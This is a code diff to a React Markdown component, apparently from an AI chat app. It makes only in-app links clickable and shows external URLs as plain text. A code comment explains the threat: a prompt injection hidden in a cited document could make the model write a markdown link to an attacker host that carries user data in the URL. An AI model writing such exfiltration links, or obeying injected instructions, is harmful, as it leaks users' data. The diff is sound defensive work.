@@ -1,10 +1,38 @@
 import ReactMarkdown, { type Components } from 'react-markdown'
+import type { ReactNode } from "react";
 import remarkGfm from "remark-gfm";
 
 type Props = {
     content: string
     // Replace the rendering of some elements, e.g. the links of the cited sources.
     components?: Components
+}
+
+/** A path of the app ("/…", not "//host") or an anchor of the page. */
+function isInternalHref(href: string | undefined): boolean {
+    return !!href && (/^\/(?![/\\])/.test(href) || href.startsWith("#"));
+}
+
+/**
+ * Links written in the text: only those inside the app are clickable. An external one is shown with its URL in clear,
+ * not clickable: a prompt injection hidden in a document could make the model write [Voir](https://attacker/?d=<data>).
+ */
+export function SafeLink({ href, children }: { href?: string; children?: ReactNode }) {
+    if (isInternalHref(href)) {
+        return (
+            <a href={href} target="_blank" rel="noopener noreferrer" className="font-medium underline underline-offset-4 hover:text-primary">
+                {children}
+            </a>
+        );
+    }
+
+    const text = typeof children === "string" ? children : null;
+    return (
+        <span>
+            {children}
+            {href && href !== text && <span className="break-all text-muted-foreground"> ({href})</span>}
+        </span>
+    );
 }
 
 export function Markdown({ content, components }: Props) {
@@ -75,16 +103,7 @@ export function Markdown({ content, components }: Props) {
                 ),
 
                 // Liens
-                a: ({ children, href }) => (
-                    <a
-                        href={href}
-                        target="_blank"
-                        rel="noopener noreferrer"
-                        className="font-medium underline underline-offset-4 hover:text-primary"
-                    >
-                        {children}
-                    </a>
-                ),
+                a: ({ children, href }) => <SafeLink href={href}>{children}</SafeLink>,
 
                 // Listes
                 ul: ({ children }) => (
